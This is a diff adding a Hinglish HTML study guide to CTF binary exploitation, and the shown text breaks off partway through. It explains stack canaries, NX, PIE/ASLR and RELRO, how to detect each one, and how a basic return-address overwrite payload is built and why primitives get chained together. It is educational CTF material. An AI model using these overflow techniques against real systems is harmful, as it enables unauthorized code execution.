@@ -1,0 +1,652 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>CTF Pwn — Complete Solve-Flow (Recon → Flag)</title>
+<style>
+:root{
+  --bg:#15102b; --bg2:#1c1640; --card:#201a44; --border:#352a66;
+  --text:#e8e4ff; --dim:#a79bd1;
+  --cat1:#ff5577; --cat2:#b388ff; --cat3:#39ff9e; --cat4:#ffc93c;
+}
+*{box-sizing:border-box}
+body{
+  background:linear-gradient(180deg,#15102b,#0f0c22 40%,#15102b);
+  color:var(--text); font-family:'Segoe UI',Roboto,Arial,sans-serif;
+  margin:0; padding:20px; line-height:1.68;
+}
+h1{
+  font-size:2em; text-align:center;
+  background:linear-gradient(90deg,var(--cat1),var(--cat2),var(--cat3));
+  -webkit-background-clip:text; background-clip:text; color:transparent;
+  margin-bottom:4px;
+}
+.subtitle{text-align:center;color:var(--dim);margin-bottom:24px;font-size:1.03em}
+.toc{background:var(--card); border:1px solid var(--border); border-radius:14px; padding:18px 22px; max-width:920px; margin:0 auto 30px auto}
+.toc h2{margin-top:0;color:var(--cat4)}
+.toc ol{padding-left:20px}
+.toc a{color:var(--cat2); text-decoration:none}
+.toc a:hover{text-decoration:underline}
+.card{background:var(--card); border:1px solid var(--border); border-radius:14px; max-width:920px; margin:0 auto 22px auto; padding:0; overflow:hidden}
+.card summary{cursor:pointer; padding:16px 20px; font-size:1.2em; font-weight:600; list-style:none; display:flex; justify-content:space-between; align-items:center; background:var(--bg2)}
+.card summary::-webkit-details-marker{display:none}
+.card summary:after{content:"+"; font-size:1.4em; color:var(--dim)}
+.card[open] summary:after{content:"\2212"}
+.card .inner{padding:20px 22px}
+.badge{font-size:0.6em; font-weight:700; padding:3px 10px; border-radius:20px; margin-right:10px; white-space:nowrap}
+.b-red{background:rgba(255,85,119,.18); color:var(--cat1); border:1px solid var(--cat1)}
+.b-yellow{background:rgba(255,201,60,.18); color:var(--cat4); border:1px solid var(--cat4)}
+.b-white{background:rgba(168,160,220,.15); color:var(--dim); border:1px solid var(--dim)}
+.b-green{background:rgba(57,255,158,.15); color:var(--cat3); border:1px solid var(--cat3)}
+h3{color:var(--cat2); border-bottom:1px solid var(--border); padding-bottom:6px; margin-top:30px}
+h4{color:var(--cat4); margin-top:22px}
+.step-box{border:1px solid var(--border); border-radius:12px; padding:16px 18px; margin:18px 0; background:rgba(255,255,255,.02)}
+.step-label{color:var(--cat2); font-weight:700; font-size:0.85em; text-transform:uppercase; letter-spacing:0.05em}
+.read-box{background:rgba(179,136,255,.08); border-left:4px solid var(--cat2); padding:12px 16px; border-radius:8px; margin:12px 0}
+.read-box b{color:var(--cat2)}
+.decision-box{background:rgba(255,201,60,.1); border:2px dashed var(--cat4); padding:14px 16px; border-radius:10px; margin:12px 0}
+.decision-box b{color:var(--cat4)}
+.attack-box{background:rgba(255,85,119,.1); border-left:4px solid var(--cat1); padding:12px 16px; border-radius:8px; margin:14px 0}
+.attack-box b{color:var(--cat1)}
+.analogy-box{background:rgba(179,136,255,.1); border-left:4px solid var(--cat2); padding:12px 16px; border-radius:8px; margin:14px 0}
+.analogy-box b{color:var(--cat2)}
+pre{background:#0d0a1f; border:1px solid var(--border); border-radius:10px; padding:14px 16px; overflow-x:auto; font-size:0.9em; color:#c9f7d8; margin:10px 0}
+.codebox{position:relative; margin:10px 0}
+.copy-btn{position:absolute; top:8px; right:8px; background:var(--cat2); color:#1c1640; border:none; border-radius:6px; padding:4px 10px; font-size:0.78em; cursor:pointer; font-weight:700}
+.copy-btn:hover{background:var(--cat3)}
+.scroll-x{overflow-x:auto; margin:14px 0}
+table{border-collapse:collapse; width:100%; min-width:480px}
+th,td{border:1px solid var(--border); padding:8px 12px; text-align:left; font-size:0.92em}
+th{background:var(--bg2); color:var(--cat4)}
+tr:nth-child(even){background:rgba(255,255,255,.02)}
+code{background:rgba(179,136,255,.12); padding:1px 6px; border-radius:5px; color:#c9b8ff; font-size:0.92em}
+.branch{margin:8px 0 8px 14px; padding-left:14px; border-left:3px solid var(--cat4)}
+.branch b{color:var(--cat4)}
+</style>
+</head>
+<body>
+
+<h1>🏴 CTF Pwn — Complete Solve-Flow</h1>
+<p class="subtitle">Recon se FLAG tak — ek hi reusable decision-tree, kisi bhi naye binary pe chalega</p>
+
+<div class="toc">
+<h2>📑 Index</h2>
+<ol>
+<li><a href="#why">Ye file kyun — recon aur exploit ka GAP fill karna</a></li>
+<li><a href="#protections">🔴 Protections DEEPLY — kyun bane, andar kaise kaam karte hai</a></li>
+<li><a href="#otheros">🟡 Baki OS mein — Windows aur macOS ke equivalents</a></li>
+<li><a href="#payload-internals">🔴 Payload ANDAR se kaise kaam karta hai — bina ratta maare</a></li>
+<li><a href="#primitives">🔴 Primitives + Chaining — chhota bypass bhi "ek door" hota hai</a></li>
+<li><a href="#step0">Step 0 — checksec: SABSE PEHLA kadam, isi se sab decide hota hai</a></li>
+<li><a href="#branchA">Branch A — SABKUCH OFF (easiest)</a></li>
+<li><a href="#branchB">Branch B — Canary ON</a></li>
+<li><a href="#branchC">Branch C — NX ON</a></li>
+<li><a href="#branchD">Branch D — PIE ON</a></li>
+<li><a href="#gdb">GDB for CTF — offset-finding + crash-analysis, command-by-command</a></li>
+<li><a href="#fullsolve">Poora worked-example — ek binary, start se FLAG tak</a></li>
+<li><a href="#checklist">Master checklist — kisi bhi naye CTF binary pe chaspa karne ke liye</a></li>
+</ol>
+</div>
+
+<!-- ================= WHY ================= -->
+<details class="card" id="why" open>
+<summary><span><span class="badge b-red">🔴 PEHLE YE SAMAJH</span>Ye file kyun — recon aur exploit ka GAP fill karna</span></summary>
+<div class="inner">
+
+<p>Teri exact problem ye thi: <i>"recon karke info mil gaya, par ab payload KAISE/KYA likhu, pata nahi."</i> Ye bilkul sahi gap hai — kyunki <code>zero-day-recon-deep.html</code> sirf INFORMATION nikalna sikhati hai. Ye file us INFORMATION ko seedha EXPLOIT-SCRIPT mein convert karna sikhati hai.</p>
+
+<div class="decision-box">
+<b>Core insight jo poori file ka base hai:</b><br>
+Har CTF pwn-challenge mein exploit KAISA likhoge — ye ek hi command decide karta hai: <code>checksec</code>. Uska output 4 protections dikhata hai (Canary, NX, PIE, RELRO), aur in 4 ki combination se pata chalta hai konsa EXACT "branch" (strategy) follow karni hai. Isiliye ye file checksec ke around organized hai — pehle checksec padhna seekhenge, phir uske HAR combination ke liye poora exploit-tareeka.
+</div>
+
+<div class="read-box">
+<b>🔴 Reusability — ye hi tera asli sawaal tha:</b> "Ek ka example dene se naya CTF mein phir atkunga" — sahi dar hai. Isliye ye file EK specific challenge ka solution nahi hai, ye hai <b>"checksec ka output X hai → tujhe YE strategy follow karni hai"</b> wala universal mapping. Kal jo bhi naya binary mile, bas uska checksec-output yahan match kar — turant pata chal jaayega kis branch (A/B/C/D) mein jaana hai.
+</div>
+
+</div>
+</details>
+
+<!-- ================= PROTECTIONS DEEP ================= -->
+<details class="card" id="protections" open>
+<summary><span><span class="badge b-red">🔴 MUST MASTER</span>Protections DEEPLY — kyun bane, andar kaise kaam karte hai</span></summary>
+<div class="inner">
+
+<div class="read-box">
+<b>🔴 Pehle "WHY" samajh — bahut important context:</b> 1990s-2000s mein stack-overflow exploit likhna BAHUT aasaan tha — koi protection thi hi nahi, seedha return-address overwrite karo, shellcode stack pe daalo, chala do. Itne attacks hue ki OS aur compiler-developers ne isi exact attack-pattern ko ROKNE ke liye ye 4 protections banayi. <b>Important:</b> ye protections BUG ko FIX nahi karte (bug code mein hi rehta hai), wo sirf us bug ko EXPLOIT karna MUSHKIL bana dete hai. Isiliye har protection ek SPECIFIC purani-attack-technique ko target karke bani hai — agar tujhe pata ho "kis purani technique ko ye rokta hai," andar-se-kaam-karna samajh aayega.
+</div>
+
+<h3>1. 🔴 Stack Canary — "overflow HONE se pehle hi pakad lo"</h3>
+<div class="analogy-box"><b>Analogy:</b> Socho ek building mein, har floor ke end pe ek "canary in coal mine" (purane zamane mein miners asli chidiya le jaate the coal-mine mein — agar gas-leak hoti, chidiya pehle marti, miners ko warning mil jaati). Yahi idea hai — ek RANDOM value function ke start pe "plant" ki jaati hai, buffer aur return-address ke BEECH mein. Function khatam hone se pehle check hota hai "kya ye value abhi bhi wahi hai?" Agar overflow hua, ye value sabse pehle "mar" jaati hai (overwrite ho jaati hai) — program ko pata chal jaata hai "kuch gadbad hai," crash kar deta hai TURANT, return-address tak pahunchne se pehle hi.</div>
+<div class="step-box">
+<div class="step-label">Mechanism — andar kya hota hai</div>
+<pre>; Function PROLOGUE mein (compiler khud add karta hai):
+mov rax, fs:0x28        ; ek RANDOM value uthao (thread-local-storage se)
+mov [rbp-0x8], rax       ; canary ko stack pe "plant" karo
+
+; ... function ka asli kaam ...
+
+; Function EPILOGUE mein (return se THEEK pehle):
+mov rax, [rbp-0x8]       ; canary wapas uthao
+sub rax, fs:0x28          ; original value se COMPARE karo (xor/sub se)
+je  safe_return           ; agar SAME hai, normal return karo
+call __stack_chk_fail     ; agar DIFFERENT hai, crash karo (overflow detect ho gaya)
+safe_return:
+...</pre>
+</div>
+<div class="step-box">
+<div class="step-label">Verify/Detect — kaise pata chalega canary hai</div>
+<pre>$ checksec --file=./chall
+Canary: Found
+
+$ objdump -d chall | grep stack_chk
+  401180: call   stack_chk_fail@plt   <- ye line dikhna hi confirm karta hai canary ON hai</pre>
+<p>📌 Agar <code>checksec</code> "No canary found" bole, aur <code>objdump</code> mein <code>stack_chk</code> kahin na mile — canary OFF hai, confirm.</p>
+</div>
+<div class="attack-box"><b>🎯 Isse exploit pe kya asar:</b> Agar tu seedha buffer se return-address tak overflow kare (canary ko BEECH mein chhedte hue), program <code>*** stack smashing detected ***</code> bolke crash karega, shell NAHI milega — chahe tera target-address 100% sahi ho. Isiliye Canary ON dikhte hi, <a href="#branchB">Branch B</a> ka extra-step zaroori hai.</div>
+
+<h3>2. 🔴 NX (No-eXecute) — "stack pe CODE nahi chalega"</h3>
+<div class="analogy-box"><b>Analogy:</b> Socho ek building mein do tarah ke rooms hai — "STORAGE rooms" (jahan saaman rakha jaata hai, koi activity nahi) aur "WORK rooms" (jahan kaam hota hai). Purane zamane mein koi restriction nahi thi — tu storage-room mein bhi kaam kar sakta tha. NX ka matlab: ab STACK ko officially "storage-only" mark kar diya gaya — wahan DATA to rakh sakte ho, par agar CPU wahan se koi "instruction CHALANE" ki koshish kare, turant block ho jaata hai.</div>
+<div class="step-box">
+<div class="step-label">Mechanism — andar kya hota hai</div>
+<p>Modern CPUs ke memory-pages ek extra "bit" rakhte hai — <b>execute-permission bit</b>. OS jab stack ki memory allocate karta hai, is bit ko "NO" set kar deta hai. Jab CPU wahan se koi instruction FETCH karke CHALANE ki koshish karta hai, hardware-level pe hi reject ho jaata hai — <code>SIGSEGV</code> (segmentation fault) aata hai, CPU tak pahuncha hi nahi.</p>
+</div>
+<div class="step-box">
+<div class="step-label">Verify/Detect</div>
+<pre>$ checksec --file=./chall
+NX: enabled
+
+$ readelf -l chall | grep -A1 GNU_STACK
+GNU_STACK   ...   RW    <- sirf Read+Write, EXECUTE (E) nahi
+# agar NX OFF hota: RWE  <- Read+Write+EXECUTE, teeno</pre>
+</div>
+<div class="attack-box"><b>🎯 Isse exploit pe kya asar:</b> Purana tareeka tha — overflow se apna shellcode stack pe likho, phir return-address ko USI shellcode ke address pe point karo. NX ON hone ke baad, CPU wahan jump to kar lega, par CHALANE ki koshish karte hi crash. Isiliye tujhe <a href="#branchC">Branch C</a> follow karna padega — apna NAYA code nahi, EXISTING code (win-function/system/ROP) call karna padega.</div>
+
+<h3>3. 🔴 PIE + ASLR — "addresses har baar RANDOM"</h3>
+<div class="analogy-box"><b>Analogy:</b> Socho ek purani building mein har room-number FIXED hai (Room 101 hamesha 101 hi rahega) — attacker ek baar naksha dekh le, hamesha kaam aayega. ASLR/PIE ka matlab: ab HAR BAAR jab building "khulti" hai (program start hota hai), saare room-numbers RANDOMLY reshuffle ho jaate hai. Attacker ka purana naksha agli baar bekaar ho jaata hai.</div>
+<div class="step-box">
+<div class="step-label">Mechanism — ASLR vs PIE mein fark (important nuance)</div>
+<p><b>ASLR</b> — ye ek OS-level feature hai, stack/heap/libc ke base-addresses ko RANDOMIZE karta hai, HAMESHA se tha (chahe binary kaisa bhi compiled ho).</p>
+<p><b>PIE</b> — ye ek COMPILE-TIME option hai (<code>-fPIE</code> flag se) jo MAIN BINARY ko bhi "relocatable" bana deta hai — matlab binary KHUD bhi ASLR se random-jagah load ho sakta hai. PIE OFF ho to binary hamesha FIXED address (jaise <code>0x400000</code>) pe load hoga, chahe ASLR system mein ON hi kyun na ho.</p>
+<p>📌 Isiliye tune abhi tak jo bhi <code>nm</code>/<code>objdump</code> se address nikala (jaise <code>0x401196</code>), wo <b>PIE OFF honeki wajah se FIXED aur reliable</b> tha. PIE ON hone pe, wahi function HAR baar ALAG absolute-address pe milega.</p>
+</div>
+<div class="step-box">
+<div class="step-label">Verify/Detect</div>
+<pre>$ checksec --file=./chall
+PIE: enabled
+
+$ readelf -h chall | grep Type
+Type: DYN (Position-Independent Executable)   <- PIE ON
+# PIE OFF hota to: Type: EXEC (Executable file)</pre>
+<p>📌 <b>Live-verify ka ek aasaan tareeka:</b> binary ko DO baar chalao, dono baar GDB se <code>main</code> ka address print karo — agar PIE ON hai, DONO baar ALAG address dikhega. PIE OFF hai to HAMESHA SAME address dikhega.</p>
+</div>
+<div class="attack-box"><b>🎯 Isse exploit pe kya asar:</b> Tera hardcoded <code>TARGET_ADDR</code> (jaise <code>0x401196</code>) sirf TAB kaam karega jab PIE OFF ho. PIE ON hote hi, pehle kisi bhi ek address ko "leak" karna ZAROORI hai (<a href="#branchD">Branch D</a>), phir usi se baaki sab calculate karna — kyunki offset-FROM-BASE hamesha SAME rehta hai, sirf BASE random hota hai.</div>
+
+<h3>4. 🟡 RELRO — "GOT-table ko read-only bana do"</h3>
+<div class="analogy-box"><b>Analogy:</b> Program mein ek "phone-book" jaisa table hota hai (GOT = Global Offset Table) — jab bhi program koi library-function (jaise <code>printf</code>) call karta hai, pehle is phone-book mein uska address DEKHTA hai, phir wahan jaata hai. Agar attacker is phone-book ko EDIT kar sake, wo <code>printf</code> ke naam ke aage APNA address likh sakta hai — phir jab bhi program "printf ko call karo" bolega, asal mein attacker-ke-function pe chala jaayega. RELRO ka matlab: is phone-book ko program-start hote hi "permanently LOCKED" (read-only) bana do.</div>
+<div class="step-box">
+<div class="step-label">Verify/Detect</div>
+<pre>$ checksec --file=./chall
+RELRO: Full RELRO    (ya "Partial RELRO" ya "No RELRO")
+
+$ readelf -d chall | grep BIND_NOW
+BIND_NOW    <- ye line dikhe to Full RELRO hai</pre>
+</div>
+<div class="attack-box"><b>🎯 Isse exploit pe kya asar (abhi sirf awareness):</b> "Full RELRO" ON ho to GOT-overwrite wala attack (ek poora advanced attack-class) possible NAHI hai. "Partial"/"No RELRO" mein GOT abhi bhi writable rehta hai — ye tab kaam ka hai jab tere paas ek "arbitrary-write" bug ho (jo abhi tere level se aage ka topic hai, 🟡 sirf naam-pehchaan rakh).</div>
+
+<div class="decision-box">
+<b>🔴 Sabse important takeaway is poore section ka:</b> Har protection ek SPECIFIC "purani attack" ko target karta hai — Canary → "seedha return-overwrite" ko rokta hai. NX → "shellcode-on-stack" ko rokta hai. PIE/ASLR → "hardcoded-address" ko rokta hai. RELRO → "GOT-overwrite" ko rokta hai. Jab checksec ka output dekhe, bas ye socho "ye kaunsi PURANI, AASAN technique ko yahan block kiya gaya hai" — usi se agla step (Branch A/B/C/D) seedha nikal aayega.
+</div>
+
+</div>
+</details>
+
+<!-- ================= OTHER OS ================= -->
+<details class="card" id="otheros">
+<summary><span><span class="badge b-yellow">🟡 BASIC AWARENESS</span>Baki OS mein — Windows aur macOS ke equivalents</span></summary>
+<div class="inner">
+
+<p>Concept SAME hai (same 4 purani-attacks ko rokna), bas naam aur tools badal jaate hai. Yahan bhi, deeply:</p>
+
+<div class="scroll-x">
+<table>
+<tr><th>Protection (Linux naam)</th><th>Windows naam</th><th>macOS naam</th></tr>
+<tr><td>Stack Canary</td><td><b>/GS</b> (Stack Cookie / Security Cookie)</td><td>Stack Canary (same naam, same concept)</td></tr>
+<tr><td>NX</td><td><b>DEP</b> (Data Execution Prevention)</td><td>NX (same naam)</td></tr>
+<tr><td>PIE/ASLR</td><td><b>ASLR</b> + <b>/DYNAMICBASE</b></td><td>PIE + ASLR (default ON since many years)</td></tr>
+<tr><td>RELRO</td><td>No direct equivalent — par <b>CFG</b> (Control Flow Guard) zyada powerful hai</td><td>Similar protections, Apple ka apna hardening</td></tr>
+</table>
+</div>
+
+<h3>🪟 Windows — har protection deeply</h3>
+
+<div class="analogy-box"><b>/GS (Stack Cookie):</b> BILKUL same canary-wala concept — ek random "cookie" value function-start pe stack pe rakhi jaati hai, return se pehle check hoti hai. Fark sirf itna — Windows isko "cookie" bolta hai, Linux "canary," idea 100% same hai.</div>
+
+<div class="analogy-box"><b>DEP (Data Execution Prevention):</b> NX ka EXACT Windows-naam — memory-pages ko "execute-mat-karo" mark karna. Same hardware execute-bit use hota hai jo Linux NX use karta hai — andar se ekdum same mechanism, bas Microsoft ne apna naam diya.</div>
+
+<div class="analogy-box"><b>ASLR + /DYNAMICBASE:</b> Windows mein ye 2008 ke baad se default-ON hai modern programs mein. <code>/DYNAMICBASE</code> compiler-flag hai (PIE jaisa) jo binary ko khud bhi randomizable banata hai — exact wahi fark jo Linux mein PIE-vs-ASLR ka tha, wahi yahan bhi hai.</div>
+
+<div class="analogy-box"><b>🟡 CFG (Control Flow Guard) — Windows ka EXTRA protection, Linux mein iska seedha equivalent nahi:</b> Ye check karta hai "jo function-pointer CALL ho raha hai, kya wo ek VALID/expected function hai, ya kuch random address?" — matlab tera wala "corrupt a function-pointer, phir use call karo" attack (jo humne MiniDNS mein discuss kiya tha) CFG ON hone pe bahut harder ho jaata hai, kyunki OS khud verify karta hai "ye call legitimate hai ya nahi."</div>
+
+<div class="step-box">
+<div class="step-label">Detect karne ka tareeka (Kali se bhi, PE-file pe)</div>
+<pre>$ rabin2 -I target.exe
+canary   true
+nx       true
+pic      true    (= ASLR/dynamicbase)
+
+# ya dumpbin (agar Windows pe ho):
+dumpbin /headers target.exe | findstr "GS NX DYNAMICBASE GUARD_CF"</pre>
+<p>📌 Yahi exact tareeka hai jo <code>zero-day-recon-deep.html</code> ke Windows-recon-section mein diya tha — <code>rabin2 -I</code> Linux/Kali se hi Windows binaries ke protections check kar leta hai, VM/real-Windows ki zaroorat nahi static-check ke liye.</p>
+</div>
+
+<h3>🍎 macOS — chhota note</h3>
+<p>macOS (Mach-O binaries) mein saare 3 core-protections (Canary, NX, PIE/ASLR) bahut saalon se DEFAULT-ON hai, almost hamesha — isliye macOS pe pwn-practice thoda kam common hai CTF-world mein (sab kuch already ON milta hai, "easy mode" binary milna rare hai). Apple ka apna ek extra-layer bhi hai — <b>SIP (System Integrity Protection)</b> — par ye OS-level protection hai (system-files ko tamper hone se bachata hai), binary-level exploit-protection nahi, isliye abhi ⚪ skip kar sakta hai.</p>
+
+<div class="decision-box">
+<b>🔴 Bottom-line takeaway:</b> Tool/naam badalte hai (<code>checksec</code>→<code>rabin2 -I</code>/<code>dumpbin</code>), par <b>DECISION-LOGIC bilkul SAME rehta hai</b> — jo bhi protection ON/OFF dikhe, usi "purani-attack-ye-rokta-hai" wale concept se Branch A/B/C/D wala socha-samjha approach har OS pe copy-paste hota hai. Isiliye abhi Linux pe deeply seekhna hi sabse zyada kaam ayega — baaki OS sirf "naam-tarjuma" hai.
+</div>
+
+</div>
+</details>
+
+<!-- ================= PAYLOAD INTERNALS ================= -->
+<details class="card" id="payload-internals" open>
+<summary><span><span class="badge b-red">🔴 MUST MASTER</span>Payload ANDAR se kaise kaam karta hai — bina ratta maare</span></summary>
+<div class="inner">
+
+<div class="read-box"><b>🔴 Ye sabse important section hai is poori file ka.</b> Formula <code>b'A'*OFFSET + p64(TARGET)</code> sirf "yaad" karne ki cheez nahi hai — ye 3 CHEEZEIN ek saath kar raha hai, har ek ki apni WAJAH hai. Jab ye 3 cheezein alag-alag samajh aa jaaye, tu KABHI confuse nahi hoga, chahe payload kitna bhi complex ho jaaye aage (canary/ROP waala).</div>
+
+<h3>Piece 1 — <code>b'A' * OFFSET</code> — "junk" kyun chahiye, kitna chahiye</h3>
+<div class="analogy-box"><b>Analogy:</b> Socho ek gali mein, tere ghar tak pahunchne ke liye tujhe PEHLE 32 ghar paar karne hai (chahe unmein kuch bhi ho), TABHI tu apne target-ghar (return-address wali jagah) tak pahunchega. <code>'A'*32</code> un 32 gharon ko "fill" karne jaisa hai — unki VALUE se farak nahi padta (kyun? neeche dekh), bas unko "paar" karna zaroori hai taaki agla byte sahi jagah gire.</div>
+<div class="step-box">
+<div class="step-label">📌 Kyun 'A' hi? Kya koi aur letter chal sakta hai?</div>
+<p>Haan, BILKUL koi bhi byte chal sakta hai (<code>'A'</code>, <code>'X'</code>, <code>0x90</code>, kuch bhi) — <b>jab tak</b>:</p>
+<ul>
+<li>Wo byte "bad-character" na ho (jaise <code>0x00</code> — agar program <code>gets</code>/<code>strcpy</code> jaisa null-terminated-function use kar raha hai, to <code>0x00</code> milte hi read/copy RUK jaayega, bacha hua payload kabhi pahunchega hi nahi)</li>
+<li>Wo buffer ke andar koi ALAG variable na ho jo program ke liye matter karta ho (jaise agar beech mein koi "flag" variable hai jo check hoti ho, to wahan specific value chahiye hogi, random junk nahi)</li>
+</ul>
+<p>📌 <code>'A'</code> (0x41) isliye popular hai kyunki ye ek "normal," readable, printable character hai — koi special-meaning nahi rakhta, GDB mein bhi aasani se "pehchana" ja sakta hai (<code>0x41414141</code> dikhte hi pata chal jaata hai "ye mera junk hai").</p>
+</div>
+
+<h3>Piece 2 — <code>p64(TARGET_ADDR)</code> — EXACT 8 bytes, EXACT order mein kyun</h3>
+<div class="step-box">
+<div class="step-label">📌 Kyun struct.pack/p64 zaroori hai, seedha number kyun nahi likh sakte</div>
+<p>Memory mein ek address sirf "ek number" nahi hota — wo RAW BYTES ke roop mein store hota hai, aur x86-64 **little-endian** hai (sabse CHHOTA byte PEHLE store hota hai — ye tune COA mein bhi dekha hoga). Agar tu seedha Python mein <code>"0x401196"</code> (text/string) bhej de, program ko wo STRING milegi, ek REAL address nahi — crash ya garbage hoga.</p>
+<pre>0x401196 ko memory mein aise store hona CHAHIYE:
+96 11 40 00 00 00 00 00
+^sabse chhota byte pehle (little-endian)
+
+p64(0x401196) EXACTLY yahi 8 bytes banata hai — tujhe khud hex-reverse karke
+likhne ki zaroorat nahi, p64() ye automatically handle karta hai.</pre>
+</div>
+<div class="attack-box"><b>🎯 Isiliye jab tu GDB mein stack ko <code>x/xg</code> se dekhega, ek address "ulta" dikh sakta hai raw-bytes mein — ye BUG nahi hai, ye little-endian hai. Confuse mat hona.</b></div>
+
+<h3>Piece 3 — OFFSET ka EXACT number kahan se aata hai, kyun 1-byte ka fark sab bigaad sakta hai</h3>
+<div class="step-box">
+<div class="step-label">Trace — buffer se return-address tak ka EXACT raasta</div>
+<pre>[buffer ke 40 bytes][saved-RBP ke 8 bytes][return-address ke 8 bytes]
+ ^ yahan se shuru        ^yahan bhi junk         ^YAHAN tera target chahiye
+   'A'*40 jaayega          chahiye (ya exact)
+
+Matlab: 'A' * 48 (40 buffer + 8 saved-rbp) + p64(TARGET)
+                  ^^ ye 48 hi tera "OFFSET" hai, formula mein</pre>
+<p>📌 Agar tune galti se sirf <code>'A'*40</code> bheja (saved-RBP ko bhool gaya), to tera "target-address" asal mein saved-RBP ki jagah gir jaayega, aur return-address pe sirf KUCH-garbage bachega — crash hoga, par TERE control wala nahi.</p>
+</div>
+<div class="attack-box"><b>🎯 Yahi wajah hai GDB-se-verify (upar GDB-section mein) itna important hai — <code>cyclic_find()</code> tujhe EXACT ye number deta hai, "guess-and-check" (40 try karo, nahi chala to 48 try karo...) ki jagah ek hi baar mein sahi number milta hai.</b></div>
+
+<h3>Poora payload ek saath, ab HAR byte ka role samajh ke</h3>
+<pre>payload = b'A' * 48 + p64(0x401196)
+           ^^^^^^^^^   ^^^^^^^^^^^^^^
+           |           └─ 8 EXACT bytes, little-endian, return-address
+           |              ki jagah EXACTLY baithte hai
+           └─ 48 "filler" bytes — inki VALUE se farak nahi padta
+              (jab tak bad-char na ho), bas COUNT sahi hona chahiye</pre>
+
+<div class="read-box"><b>🔴 Ab ye "copy-paste formula" nahi raha — ye 3 reasoned-decisions hai:</b> (1) KITNA junk chahiye aur kyun uski value matter nahi karti (2) address ko EXACT little-endian bytes mein kyun convert karna padta hai (3) EXACT offset kahan se nikalta hai aur 1-byte ka fark kyun sab bigaad deta hai. Agle kisi bhi binary pe, tu ye teeno cheezein khud reason-out kar paayega — formula "yaad" nahi karni padegi.</div>
+
+</div>
+</details>
+
+<!-- ================= PRIMITIVES ================= -->
+<details class="card" id="primitives" open>
+<summary><span><span class="badge b-red">🔴 MUST MASTER</span>Primitives + Chaining — chhota bypass bhi "ek door" hota hai</span></summary>
+<div class="inner">
+
+<div class="analogy-box"><b>Analogy:</b> Socho ek IMARAT mein ghusna hai jiske bahut saare locked-doors hai. Tera PEHLA bug ek CHHOTI chaabi deta hai — shayad sirf ek khidki khulti hai usse, poora darwaza nahi. Par us khidki se tu andar JHANK sakta hai — aur andar se tujhe ek DOOSRI chaabi dikh jaati hai, jisse ek REAL darwaza khulta hai. Yahi hai "primitive chaining" — har chhota bypass agla step KHOLTA hai, chahe wo akela bahut kaam ka na lage.</div>
+
+<h3>🔴 "Primitive" kya hota hai — exact definition</h3>
+<p>Primitive = <b>"ek bug se tujhe jo EXACT capability milti hai"</b>. Har bug alag primitive deta hai:</p>
+<div class="scroll-x">
+<table>
+<tr><th>Primitive-type</th><th>Kya milta hai</th><th>Akela kya achieve karta hai</th></tr>
+<tr><td>Read-primitive (info-leak)</td><td>Memory ki kisi value ko DEKH sakte ho</td><td>Canary/address-leak — par control-flow hijack NAHI</td></tr>
+<tr><td>Write-primitive (overflow/corruption)</td><td>Memory mein kisi jagah VALUE likh sakte ho</td><td>Control-flow-hijack SAMBHAV hai, agar sahi jagah likhe</td></tr>
+<tr><td>Arbitrary-read/write</td><td>KISI BHI address se padh/likh sakte ho (bahut powerful)</td><td>Almost HAR protection bypass ho sakta hai isse akele</td></tr>
+</table>
+</div>
+
+<div class="decision-box">
+<b>🔴 Bug-se-protection mapping (deeply, pehle discuss kiya):</b>
+<div class="branch"><b>Simple stack-overflow (sirf adjacent-overwrite)</b> → NX bypass ho sakta hai SEEDHA (ROP/ret2libc SAME bug se), par Canary/PIE ke liye ALAG primitive (leak) chahiye — sirf agar program <code>fork()</code> kare to brute-force se bhi try ho sakta hai</div>
+<div class="branch"><b>Info-leak bug</b> → Canary/PIE bypass karta hai (address/value dikha deta hai), par AKELA control-flow-hijack NAHI deta — isko overflow-bug ke SAATH chain karna padta hai</div>
+<div class="branch"><b>Direct function-pointer overwrite (jaisa MiniDNS `on_cancel`)</b> → Canary AUTOMATICALLY irrelevant ho jaata hai, kyunki ye bug stack-return-address ko CHHOOTA hi nahi — protection ka "zone" hi miss ho jaata hai</div>
+<div class="branch"><b>Arbitrary-write (format-string <code>%n</code>, heap-corruption)</b> → RELRO bhi bypass (GOT-overwrite), almost sab kuch ek hi bug se</div>
+</div>
+
+<h3>🔴 "Dead-end" ka matlab — FULL-STOP nahi, "ABHI raasta nahi dikha"</h3>
+<div class="read-box">
+<b>Important mindset-rule:</b> Jab ek primitive se aage kuch na mile, ye kabhi mat bolna "ye bug bekaar hai." Instead khud se poochna:
+<ol>
+<li>Kya isi primitive se KUCH AUR bhi corrupt ho sakta hai jo maine miss kiya?</li>
+<li>Kya program ke kisi AUR function/command mein isi primitive se aage jaaya ja sakta hai?</li>
+<li>Kya koi NAYA (dusra) bug mil sakta hai jo isi primitive ke saath CHAIN ho jaaye?</li>
+</ol>
+Real CVE-researchers mahino tak ek "dead-end-lagti" primitive ko pakde rakhte hai, kyunki eventually ek chhoti si cheez (naya input, naya feature, fresh-nazar) connection bana deti hai jo pehle dikh nahi raha tha.
+</div>
+
+<div class="attack-box"><b>🎯 Practical takeaway jab tu kisi CTF/binary pe atke:</b> Apne notes mein likh "is primitive se X try kiya, Y nahi hua" — taaki baad mein fresh-dimag se aa ke pichla-kaam dobara na karna pade, seedha agli-cheez try kar sake. Persistence + "shayad kahin aur se raasta mile" — yahi zero-day-hunting ka asli core-skill hai, sirf commands/tools nahi.</div>
+
+</div>
+</details>
+
+<!-- ================= STEP 0 ================= -->
+<details class="card" id="step0">
+<summary><span><span class="badge b-red">🔴 MUST MASTER</span>Step 0 — checksec: sabse pehla kadam</span></summary>
+<div class="inner">
+
+<div class="step-box">
+<div class="step-label">COMMAND</div>
+<pre>checksec --file=./chall</pre>
+<div class="step-label">OUTPUT (real example)</div>
+<pre>RELRO           STACK CANARY      NX            PIE
+Partial RELRO   No canary found   NX enabled    No PIE</pre>
+</div>
+
+<div class="read-box">
+<b>READING — har column ka matlab:</b>
+<div class="scroll-x">
+<table>
+<tr><th>Column</th><th>Kya batata hai</th><th>Exploit pe asar</th></tr>
+<tr><td><b>RELRO</b></td><td>GOT-table (function-pointers ka ek table) overwrite ho sakti hai ya nahi</td><td>🟡 Advanced-level attacks (GOT-overwrite) ke liye matter karta hai — abhi basic-awareness</td></tr>
+<tr><td><b>Canary</b></td><td>Stack ke upar ek "random guard-value" hai jo return-address se PEHLE check hoti hai</td><td>🔴 ON ho to seedha return-address overwrite nahi kar sakte, canary todna/bypass karna padega</td></tr>
